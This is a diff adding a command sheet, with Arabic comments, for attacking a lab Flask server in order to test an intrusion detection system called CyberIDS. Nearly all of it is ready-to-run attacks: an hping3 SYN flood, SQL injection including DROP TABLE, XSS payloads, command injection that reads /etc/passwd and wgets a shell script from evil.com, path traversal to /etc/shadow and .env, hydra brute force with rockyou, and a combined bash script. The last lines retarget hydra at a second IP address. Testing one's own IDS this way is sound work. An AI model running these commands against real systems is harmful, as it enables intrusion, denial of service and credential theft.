@@ -1,0 +1,148 @@
+============================================================
+  CyberIDS - Attack Testing Commands (Kali Linux)
+  Target: 192.168.1.120
+  [FIXED] - All commands URL-encoded to work properly
+============================================================
+
+
+=== 1. Port Scan (nmap) ===
+
+# مسح سريع
+nmap -sS -p 1-100 192.168.1.120
+
+# مسح شامل
+nmap -sS -p 1-1000 --min-rate 500 192.168.1.120
+
+
+=== 2. SYN Flood / DoS (hping3) ===
+
+# هجوم SYN Flood على منفذ Flask
+sudo hping3 -S --flood -p 5000 192.168.1.120
+
+# بمعدل محدد (200 حزمة/ثانية)
+sudo hping3 -S -p 5000 --fast 192.168.1.120
+
+
+=== 3. SQL Injection (sqlmap) ===
+
+# هجوم SQLi على صفحة تسجيل الدخول
+sqlmap -u "http://192.168.1.120:5000/login" --data="username=admin&password=test" --batch --level=3
+
+
+=== 4. SQL Injection (curl - يدوي) ===
+
+# [FIXED] تم ترميز الأحرف الخاصة بـ URL encoding
+curl -G "http://192.168.1.120:5000/login" --data-urlencode "id=1' OR '1'='1' UNION SELECT * FROM users--"
+
+curl -G "http://192.168.1.120:5000/login" --data-urlencode "id=1; DROP TABLE users--"
+
+curl -G "http://192.168.1.120:5000/login" --data-urlencode "user=admin'/**/UNION/**/SELECT/**/password/**/FROM/**/users--"
+
+
+=== 5. XSS (curl) ===
+
+# XSS كلاسيكي
+# [FIXED] استخدام --data-urlencode لترميز الأقواس
+curl -G "http://192.168.1.120:5000/login" --data-urlencode "q=<script>alert(1)</script>"
+
+# XSS عبر SVG
+curl -G "http://192.168.1.120:5000/login" --data-urlencode "search=<svg/onload=alert('XSS')>"
+
+# XSS عبر POST
+curl -X POST "http://192.168.1.120:5000/login" --data-urlencode "username=<script>document.cookie</script>" -d "password=test"
+
+# [FIXED] XSS عبر img tag - ترميز URL يدوي
+curl -G "http://192.168.1.120:5000/login" --data-urlencode "x=<img src=x onerror=alert(1)>"
+
+
+=== 6. Command Injection (curl) ===
+
+# [FIXED] كل الأوامر تستخدم --data-urlencode لترميز الأحرف الخاصة
+
+# حقن أوامر Linux
+curl -G "http://192.168.1.120:5000/login" --data-urlencode "cmd=;cat /etc/passwd"
+
+# حقن wget
+curl -G "http://192.168.1.120:5000/login" --data-urlencode "x=;wget http://evil.com/shell.sh"
+
+# حقن PowerShell
+curl -G "http://192.168.1.120:5000/login" --data-urlencode "x=;powershell -EncodedCommand base64payload"
+
+# حقن pipe
+curl -G "http://192.168.1.120:5000/login" --data-urlencode "cmd=| id"
+
+# حقن backtick
+curl -G "http://192.168.1.120:5000/login" --data-urlencode "cmd=\`whoami\`"
+
+
+=== 7. Brute Force (hydra) ===
+
+# [FIXED] يجب فك ضغط rockyou.txt قبل الاستخدام
+# الخطوة 1: فك الضغط (مرة واحدة فقط)
+sudo gunzip /usr/share/wordlists/rockyou.txt.gz
+
+# [FIXED] الخطوة 2: تشغيل الهجوم - يجب تحديد المنفذ 5000 وليس 80
+hydra -l admin -P /usr/share/wordlists/rockyou.txt -s 5000 192.168.1.120 http-post-form "/login:username=^USER^&password=^PASS^:Invalid" -t 16 -V
+
+
+=== 8. Web Scanner (nikto) ===
+
+# فحص ثغرات الويب
+nikto -h http://192.168.1.120:5000
+
+
+=== 9. Path Traversal (curl) ===
+
+curl -G "http://192.168.1.120:5000/login" --data-urlencode "file=../../../../etc/passwd"
+
+curl -G "http://192.168.1.120:5000/login" --data-urlencode "page=....//....//etc/shadow"
+
+curl "http://192.168.1.120:5000/.git/HEAD"
+
+curl "http://192.168.1.120:5000/.env"
+
+
+=== 10. سكربت شامل (تشغيل الكل) ===
+
+#!/bin/bash
+TARGET="192.168.1.120"
+
+echo "=== 1. Port Scan ==="
+nmap -sS -p 1-100 $TARGET
+
+echo "=== 2. SYN Flood (5 ثوان) ==="
+sudo timeout 5 hping3 -S --flood -p 5000 $TARGET
+
+echo "=== 3. SQL Injection ==="
+curl -G -s "http://$TARGET:5000/login" --data-urlencode "id=1' OR '1'='1' UNION SELECT * FROM users--"
+
+echo "=== 4. XSS ==="
+curl -G -s "http://$TARGET:5000/login" --data-urlencode "q=<script>alert(1)</script>"
+
+echo "=== 5. Command Injection ==="
+curl -G -s "http://$TARGET:5000/login" --data-urlencode "cmd=;cat /etc/passwd"
+
+echo "=== 6. Path Traversal ==="
+curl -G -s "http://$TARGET:5000/login" --data-urlencode "file=../../../../etc/passwd"
+
+echo "=== 7. Web Scanner ==="
+nikto -h http://$TARGET:5000
+
+echo "=== Done ==="
+
+
+============================================================
+  تنبيهات مهمة:
+  - شغّل Flask اولا وفعّل المراقبة من لوحة التحكم
+  - بعد كل هجوم سيُحظر IP الكالي تلقائيا
+  - لرفع الحظر: استخدم زر Unblock من لوحة التحكم
+  - أو أعد تشغيل Flask
+  - [مهم] نفّذ: sudo gunzip /usr/share/wordlists/rockyou.txt.gz
+    قبل استخدام Hydra
+============================================================
+sudo gunzip /usr/share/wordlists/rockyou.txt.gz
+
+
+
+sudo gunzip /usr/share/wordlists/rockyou.txt.gz
+hydra -l admin -P /usr/share/wordlists/rockyou.txt -s 5000 10.142.229.241 http-post-form "/login:username=^USER^&password=^PASS^:Invalid" -t 16 -V
